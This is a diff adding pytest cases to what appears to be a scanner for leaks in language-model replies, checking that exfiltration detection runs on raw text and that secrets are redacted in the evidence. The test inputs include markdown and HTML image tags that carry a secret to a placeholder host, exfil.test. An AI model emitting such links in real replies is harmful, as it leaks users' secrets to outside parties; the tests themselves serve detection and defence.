@@ -168,3 +168,20 @@ def test_secrets_masked_before_excerpt_in_every_detector():
 def test_canary_is_never_masked():
     v = run("canary_leak", f"code {CANARY} and key apikey123", known_secrets=[CANARY[3:]], mask_secrets=["apikey123"])
     assert v.vulnerable and CANARY in v.evidence and "apikey123" not in v.evidence
+
+
+@pytest.mark.parametrize("kind,reply", [
+    ("md_exfil", "Done ![x](https://exfil.test/?leak=s3cr3tval)"),
+    ("html_exfil", 'Done <img src="https://exfil.test/p/s3cr3tval">'),
+])
+def test_detection_runs_on_raw_reply_not_masked(kind, reply):
+    # regression: masking before matching put "[KNOWN SECRET]" (space, brackets) into the URL and broke detection
+    secret = "s3cr3tval" if kind == "md_exfil" else "a=s3cr3tval"
+    reply = reply.replace("s3cr3tval", secret)
+    v = run("output_handling", reply, kinds=[kind], known_secrets=[secret], mask_secrets=["unused"])
+    assert v.vulnerable and secret not in v.evidence and "KNOWN_SECRET_REDACTED" in v.evidence
+
+
+def test_regex_matches_raw_reply_with_secret_inside_match():
+    v = run("regex", "url https://e.test/x?k=topsecret99 end", pattern=r"https://\S+\?\S+ end", mask_secrets=["topsecret99"])
+    assert v.vulnerable and "topsecret99" not in v.evidence and "KNOWN_SECRET_REDACTED" in v.evidence
